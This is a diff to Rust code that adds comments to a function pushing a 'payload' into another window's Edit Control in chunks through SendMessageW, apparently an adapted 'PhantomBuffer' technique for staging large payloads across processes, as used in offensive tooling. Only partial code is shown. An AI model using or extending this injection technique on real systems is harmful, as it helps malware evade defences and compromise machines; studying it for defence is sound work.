@@ -9,6 +9,12 @@ const EM_REPLACESEL: u32 = 0x00C2;
 
 const CHUNK_SIZE: usize = 1024 * 1024; // 1 MB per message
 
+// Function related to the WinAPI SendMessageW
+// Some changes where made from the original PhantomBuffer to make it reliable with larger payloads
+// This changes include signaling with `EM_SETLIMITTEXT` to increase the Edit Control buffer size
+// this can make the technique reliable with payload up to 2GB.
+// The original technique used only `WM_SETTEXT` to send the payload but in my case i found out that
+// to handle larger payloads I found that you can actually move to where you want to deliver the payload
 pub fn send_message(target_window: HWND, raw_data: &mut Vec<u8>) -> bool {
     unsafe {
         if !IsWindow(Some(target_window)).as_bool() {
@@ -54,6 +60,7 @@ pub fn send_message(target_window: HWND, raw_data: &mut Vec<u8>) -> bool {
                 let mut buf = chunk.to_vec();
                 buf.extend_from_slice(&[0x00, 0x00]); // EM_REPLACESEL also needs a terminator
 
+                // Find the current text lenght
                 let len = SendMessageW(
                     target_window,
                     WM_GETTEXTLENGTH,
@@ -62,12 +69,15 @@ pub fn send_message(target_window: HWND, raw_data: &mut Vec<u8>) -> bool {
                 )
                 .0 as usize;
 
+                // Moves the carte just past the last character
                 SendMessageW(
                     target_window,
                     EM_SETSEL,
                     Some(WPARAM(len)),
                     Some(LPARAM(len as isize)),
                 );
+
+                // Replaces the "Empty Section" with new text
                 SendMessageW(
                     target_window,
                     EM_REPLACESEL,
